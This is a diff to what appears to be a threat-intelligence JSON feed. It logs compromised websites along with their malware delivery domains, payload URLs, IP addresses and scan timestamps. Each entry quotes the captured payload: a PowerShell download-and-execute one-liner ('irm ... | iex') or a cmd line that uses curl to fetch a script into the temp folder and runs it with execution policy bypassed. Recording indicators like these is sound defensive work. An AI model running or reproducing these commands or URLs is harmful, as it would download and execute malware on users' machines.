@@ -1,5 +1,48 @@
 [
   {
+    "UrlDomain": "mobius.pe",
+    "DeliveryUrl": [
+      "prediyama.icu"
+    ],
+    "PayloadUrl": [
+      "https://prediyama.icu/ofnTgyTO7dVRQL4i=72d216872c5d15a0"
+    ],
+    "IP": [
+      "179.61.12.113"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://prediyama[.]icu/ofnTgyTO7dVRQL4i=72d216872c5d15a0' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://prediyama.icu/ofnTgyTO7dVRQL4i=72d216872c5d15a0"
+    ],
+    "ReportId": "cmxs7211x05lx0omle1hssyjv",
+    "ScannedAt": "2026-12-17T23:32:11.936000+00:00"
+  },
+  {
+    "UrlDomain": "valotri.com",
+    "DeliveryUrl": [
+      "gldenllc.com"
+    ],
+    "PayloadUrl": [
+      "https://gldenllc.com/ePU8Z"
+    ],
+    "IP": [
+      "104.21.66.37"
+    ],
+    "Related": [
+      {
+        "Value": "https://gldenllc.com/ePU8Z\\",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1",
+    "ResolvedDownloadUrl": [
+      "https://gldenllc.com/ePU8Z\\"
+    ],
+    "ReportId": "cmxs71jtw05lb0oml4tjwptcq",
+    "ScannedAt": "2026-12-17T23:31:49.338000+00:00"
+  },
+  {
     "UrlDomain": "supabetbd.com",
     "DeliveryUrl": [
       "gldenllc.com",
@@ -2650,27 +2693,5 @@
     ],
     "ReportId": "cmxpegxor003t0omlqg4yek2r",
     "ScannedAt": "2026-12-16T00:36:26.070000+00:00"
-  },
-  {
-    "UrlDomain": "mut-haber.com.tr",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://nersdeoyioyrpr.com/h"
-    ],
-    "IP": [
-      "104.21.64.3"
-    ],
-    "Related": [
-      {
-        "Value": "nersdeoyioyrpr.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "iex(irm nersdeoyioyrpr[.]com/h)",
-    "ResolvedDownloadUrl": [
-      "https://nersdeoyioyrpr.com/h"
-    ],
-    "ReportId": "cmxpc4xbr00090oml3n5l5kpw",
-    "ScannedAt": "2026-12-15T23:31:06.581000+00:00"
   }
 ]
